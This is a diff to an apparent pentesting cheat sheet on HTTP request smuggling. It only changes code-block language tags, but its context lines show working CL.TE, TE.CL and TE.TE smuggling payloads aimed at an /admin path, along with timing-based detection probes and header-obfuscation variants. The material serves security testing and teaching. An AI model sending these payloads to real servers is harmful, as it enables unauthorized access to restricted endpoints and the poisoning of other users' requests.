@@ -40,13 +40,13 @@ HTTP request smuggling occurs when two HTTP processors disagree about where one 
 <summary>CL.TE (Front: Content-Length, Back: Transfer-Encoding)</summary>
 
 {% code title="Basic CL.TE smuggle to /admin" overflow="wrap" %}
-```text
+```http
 POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1\r\n\r\n
 ```
 {% endcode %}
 
 {% code title="CL.TE detection (differential timing)" overflow="wrap" %}
-```text
+```http
 POST / HTTP/1.1\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nG
 ```
 {% endcode %}
@@ -58,13 +58,13 @@ POST / HTTP/1.1\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\
 <summary>TE.CL (Front: Transfer-Encoding, Back: Content-Length)</summary>
 
 {% code title="Basic TE.CL smuggle to /admin" overflow="wrap" %}
-```text
+```http
 POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n5c\r\nGPOST /admin HTTP/1.1\r\nContent-Length: 15\r\n\r\nx=1\r\n0\r\n\r\n
 ```
 {% endcode %}
 
 {% code title="TE.CL detection" overflow="wrap" %}
-```text
+```http
 POST / HTTP/1.1\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ
 ```
 {% endcode %}
@@ -76,7 +76,7 @@ POST / HTTP/1.1\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ
 <summary>TE.TE (Transfer-Encoding Obfuscation)</summary>
 
 {% code title="Case variation in second header" overflow="wrap" %}
-```text
+```http
 Transfer-Encoding: chunked\r\nTransfer-encoding: cow
 ```
 {% endcode %}
@@ -88,19 +88,19 @@ Transfer-Encoding : chunked
 {% endcode %}
 
 {% code title="Duplicate TE headers" overflow="wrap" %}
-```text
+```http
 Transfer-Encoding: chunked\r\nTransfer-Encoding: identity
 ```
 {% endcode %}
 
 {% code title="Tab character separator" overflow="wrap" %}
-```text
+```http
 Transfer-Encoding:\tchunked
 ```
 {% endcode %}
 
 {% code title="Newline in value" overflow="wrap" %}
-```text
+```http
 Transfer-Encoding:\nchunked
 ```
 {% endcode %}
